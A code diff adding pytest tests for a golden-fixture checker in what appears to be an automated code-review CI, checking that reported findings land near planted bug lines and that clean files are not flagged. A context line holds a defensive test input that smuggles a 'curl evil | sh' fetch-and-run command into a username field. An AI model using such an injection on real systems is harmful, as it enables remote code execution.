@@ -457,3 +457,54 @@ class TestRepositoryHygiene:
         assert pattern.match("... //depot/t.py") is None
         assert re.fullmatch(r"[\w.\-]+", "jsmith")
         assert not re.fullmatch(r"[\w.\-]+", "x'; curl evil | sh; '")
+
+
+# ------------------------------------------------------------------------- golden-fixture checker logic
+
+def _load_run_golden():
+    path = Path(__file__).resolve().parent / "code_review_ci" / "run_golden.py"
+    spec = importlib.util.spec_from_file_location("run_golden_under_test", path)
+    module = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(module)
+    return module
+
+
+run_golden = _load_run_golden()
+MANIFEST = {"tolerance": 3, "bugs": {"bug.py": {"line": 10}}, "clean": ["ok.py"]}
+
+
+class TestGoldenChecker:
+    def test_lines_mentioned_parses_single_and_ranges(self):
+        assert run_golden.lines_mentioned("- line 10: x\n- Lines 4-7: y\n- line 99") == [10, 4, 7, 99]
+        assert run_golden.lines_mentioned("no numbers here") == []
+
+    def test_finding_near_planted_line_passes(self):
+        sections = [("fixtures/bug.py", "- line 12: return inside loop")]
+        assert run_golden.check_findings(sections, MANIFEST, split_review.paths_match) == []
+
+    def test_finding_far_from_planted_line_fails(self):
+        sections = [("fixtures/bug.py", "- line 40: something else")]
+        problems = run_golden.check_findings(sections, MANIFEST, split_review.paths_match)
+        assert problems and "within 3 of 10" in problems[0]
+
+    def test_missing_finding_fails(self):
+        problems = run_golden.check_findings([], MANIFEST, split_review.paths_match)
+        assert problems == ["bug.py: no finding reported"]
+
+    def test_flagged_clean_file_fails(self):
+        sections = [("fixtures/bug.py", "- line 10: x"), ("/ws/fixtures/ok.py", "- line 1: false alarm")]
+        problems = run_golden.check_findings(sections, MANIFEST, split_review.paths_match)
+        assert problems == ["ok.py: clean control file was flagged"]
+
+    def test_manifest_matches_the_fixture_files(self):
+        fixtures = Path(__file__).resolve().parent / "code_review_ci" / "fixtures"
+        import json
+        manifest = json.loads((fixtures / "expected.json").read_text(encoding="utf-8"))
+        for name, spec in manifest["bugs"].items():
+            assert (fixtures / name).exists(), name
+            assert 1 <= spec["line"] <= len((fixtures / name).read_text(encoding="utf-8").splitlines()), name
+        for name in manifest["clean"]:
+            assert (fixtures / name).exists(), name
+        # Fixtures must stay valid Python (they are linted by CI) even though they contain logic bugs.
+        for path in fixtures.glob("*.py"):
+            compile(path.read_text(encoding="utf-8"), str(path), "exec")
